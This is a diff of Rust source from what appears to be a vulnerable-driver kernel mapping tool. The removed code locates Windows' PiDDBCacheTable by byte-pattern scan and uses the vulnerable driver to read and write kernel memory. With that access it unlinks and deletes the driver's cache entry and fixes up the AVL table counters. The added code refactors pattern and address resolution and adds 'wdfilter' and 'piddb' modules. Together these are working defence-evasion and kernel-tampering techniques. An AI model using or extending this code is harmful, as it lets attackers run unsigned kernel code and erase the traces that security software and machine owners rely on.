@@ -1,15 +1,14 @@
-use std::mem::offset_of;
+pub mod wdfilter;
+pub mod piddb;
+
 use goblin::pe::PE;
-use iced_x86::{Decoder, DecoderOptions};
-use peload_rs::backend::LoaderBackend;
-use winkernl_rs::sys::{LIST_ENTRY, NTSTATUS, RTL_AVL_TABLE, ULONG, UNICODE_STRING};
-use x86_64::VirtAddr;
+use winkernl_rs::sys::{LIST_ENTRY, NTSTATUS, UNICODE_STRING};
 use crate::DriverMap;
-use crate::helper::to_wide;
 use crate::mapper::err::MapErr;
 use crate::mapper::module::get_module_from_modules;
 use crate::mapper::VulnDriverMap;
-
+use iced_x86::{Decoder, DecoderOptions};
+use x86_64::VirtAddr;
 
 #[repr(C)]
 #[derive(Default)]
@@ -28,94 +27,63 @@ struct PatternSearch {
 }
 
 
-
 impl<'a, T: DriverMap> VulnDriverMap<'a, T> {
-    pub fn find_and_delete_piddbcache_avl(&mut self, cache_table: u64, timestamp: u32, name: &str) -> Result<*const PiDDBCacheEntry, MapErr<T::E>> {
-        let mut driver_name_w = to_wide(name);
-        let char_count = driver_name_w.len() - 1;
-        let length_bytes = (char_count * size_of::<u16>()) as u16;
-        let max_length_bytes = (driver_name_w.len() * size_of::<u16>()) as u16;
-
-        let mut lookup_entry = PiDDBCacheEntry {
-            driver_name: UNICODE_STRING {
-                Length: length_bytes,
-                MaximumLength: max_length_bytes,
-                Buffer: driver_name_w.as_mut_ptr(),
-            },
-            time_date_stamp: timestamp,
-            ..Default::default()
-        };
-        self.call_rtl_lookup_elm(cache_table as _, &mut lookup_entry)
-    }
-
-    pub fn clear_piddb_cache(&mut self) -> Result<(), MapErr<T::E>> {
-        let piddb_cache_table_pat = [
-            PatternSearch {
-                pattern: vec![Some(0x66), Some(0x03), Some(0xD2), Some(0x48), Some(0x8D), Some(0x0D)],
-                offset: 0,
-            },
-            PatternSearch {
-                pattern: vec![Some(0x48), Some(0x8B), Some(0xF9), Some(0x33), Some(0xC0), Some(0x48), Some(0x8D), Some(0x0D)],
-                offset: 2,
-            },
-        ];
-
-        let mut piddb_cache_table = None;
-        for (_, search) in piddb_cache_table_pat.iter().enumerate() {
-            if let Some(address) = self.find_pattern_in_section("PAGE", &search.pattern)? {
-                piddb_cache_table = Some(address + search.offset as u64);
-                break;
+    fn search_pattern(&mut self, patterns: &[PatternSearch], module: &str, path: &str, sec_name: &str) -> Result<Option<u64>, MapErr<T::E>> {
+        for search in patterns {
+            if let Some(address) = self.find_pattern_in_section(module, path, sec_name, &search.pattern)? {
+                return Ok(Some(address + search.offset as u64))
             }
         }
-        let piddb_table_insn = piddb_cache_table.ok_or(MapErr::PidbCacheNotFound)?;
-        let mut buf_insn = [0u8; 160];
-        self.vuln_read_memory(VirtAddr::new(piddb_table_insn), &mut buf_insn)?;
-        let mut dec = Decoder::with_ip(64, &buf_insn, piddb_table_insn, DecoderOptions::NONE);
-        let mut cache_table = None;
-        for _ in 0..10 {
-            let insn = dec.decode();
-            if insn.is_ip_rel_memory_operand() {
-                cache_table = Some(insn.ip_rel_memory_address());
-                break;
-            }
-        }
-        let drv_data = std::fs::read(&self.driver_path).map_err(MapErr::ReadFile)?;
-        let drv_pe = PE::parse(&drv_data).map_err(MapErr::ParsePe)?;
-        let timestamp = drv_pe.header.coff_header.time_date_stamp;
-        let cache_table = cache_table.ok_or(MapErr::PiddbCacheInvalid)?;
-        let drv_name = self.name.clone();
-        let finded = self.find_and_delete_piddbcache_avl(cache_table, timestamp, &drv_name)?;
-        if finded.is_null() {
-            return Err(MapErr::PiddbEntryNotFound);
-        }
-        let finded = finded as u64;
-        let list = self.read_memory_t::<LIST_ENTRY>(finded + offset_of!(PiDDBCacheEntry, list) as u64)?;
-
-        let back = list.Blink as u64;
-        let next = list.Flink as u64;
-        self.write_memory_t(back + offset_of!(LIST_ENTRY, Flink) as u64, next)?;
-        self.write_memory_t(next + offset_of!(LIST_ENTRY, Blink) as u64, back)?;
-
-        let res = self.call_rtl_delete_elm(cache_table as _, finded as _)?;
-        if !res {
-            return Err(MapErr::PiddbDeleteEntry);
-        }
-
-        let delete_count_addr = cache_table + offset_of!(RTL_AVL_TABLE, DeleteCount) as u64;
-        let delete_count = self.read_memory_t::<ULONG>(delete_count_addr)?;
-        if delete_count > 0 {
-            self.write_memory_t(delete_count_addr, delete_count - 1)?;
-        }
-        Ok(())
+        Ok(None)
     }
 
 
-    pub fn find_pattern_in_section(&self, sec_name: &str, pattern: &[Option<u8>]) -> Result<Option<u64>, MapErr<T::E>> {
-        let module = get_module_from_modules("ntoskrnl.exe", &self.loaded).map_err(MapErr::GetModule)?;
+    pub fn read_and_resolve_rel_addr(&mut self, addr: VirtAddr, nb_byte: usize, insn_count: Option<usize>) -> Result<Option<u64>, MapErr<T::E>> {
+        let mut buf = vec![0u8; nb_byte];
+        self.vuln_read_memory(addr, &mut buf)?;
+        Ok(Self::resolve_rel_addr(&buf, addr.as_u64(), insn_count))
+    }
+
+    fn resolve_rel_addr(buf: &[u8], addr: u64, insn_count: Option<usize>) -> Option<u64> {
+        let mut dec = Decoder::with_ip(64, buf, addr, DecoderOptions::NONE);
+        match insn_count {
+            Some(count) => {
+                for _ in 0..count {
+                    if !dec.can_decode() {
+                        break;
+                    }
+                    let insn = dec.decode();
+                    if insn.near_branch_target() != 0 {
+                        return Some(insn.near_branch_target())
+                    }
+                    if insn.is_ip_rel_memory_operand() {
+                        return Some(insn.ip_rel_memory_address());
+                    }
+                }
+            }
+            None => {
+                while dec.can_decode() {
+                    let insn = dec.decode();
+                    if insn.near_branch_target() != 0 {
+                        return Some(insn.near_branch_target())
+                    }
+                    if insn.is_ip_rel_memory_operand() {
+                        return Some(insn.ip_rel_memory_address());
+                    }
+                }
+            }
+        }
+
+        None
+    }
+
+
+    pub fn find_pattern_in_section(&self, module: &str, path: &str, sec_name: &str, pattern: &[Option<u8>]) -> Result<Option<u64>, MapErr<T::E>> {
+        let module = get_module_from_modules(module, &self.loaded).map_err(MapErr::ModuleNotFound)?;
         let kernel_base = module.img_base;
 
-        let file = std::fs::read(r"C:\Windows\System32\ntoskrnl.exe").map_err(MapErr::ReadFile)?;
-        let pe = goblin::pe::PE::parse(&file).unwrap();
+        let file = std::fs::read(path).map_err(MapErr::ReadFileError)?;
+        let pe = PE::parse(&file).unwrap();
 
         let pattern_len = pattern.len();
         if pattern_len == 0 {
